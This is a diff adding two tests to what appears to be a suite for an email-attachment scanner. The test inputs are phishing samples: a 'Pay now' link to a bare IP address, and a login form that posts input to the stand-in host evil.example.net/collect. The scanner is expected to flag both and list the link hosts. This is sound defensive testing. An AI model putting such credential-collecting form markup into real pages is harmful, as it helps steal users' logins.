@@ -110,6 +110,16 @@ describe('web page and image files with code in them', () => {
     const r = await analyzeFile('readme.txt', enc('<html><script>x()</script></html>'));
     expect(ids(r.findings)).toContain('html-script');
   });
+  it('checks and lists the links inside a web page attachment', async () => {
+    const r = await analyzeFile('ATT00001.htm', enc('<p>Nested test. <a href="http://192.0.2.7/nested">Pay now</a></p>'));
+    expect(r.findings.find((f) => f.id === 'link-ip')?.subject).toBe('ATT00001.htm');
+    expect(r.links).toEqual([{ text: 'Pay now (inside ATT00001.htm)', url: 'http://192.0.2.7/nested', host: '192.0.2.7' }]);
+  });
+  it('flags a form in a web page attachment and lists where it sends data', async () => {
+    const r = await analyzeFile('login.html', enc('<html><form action="https://evil.example.net/collect"><input name="u"></form></html>'));
+    expect(r.findings.some((f) => f.id === 'body-form' && f.subject === 'login.html')).toBe(true);
+    expect(r.links.some((l) => l.host === 'evil.example.net')).toBe(true);
+  });
   it('does not add the script finding to a plain static page', async () => {
     const r = await analyzeFile('page.html', enc('<html><body><p>Hello</p></body></html>'));
     expect(ids(r.findings)).not.toContain('html-script');
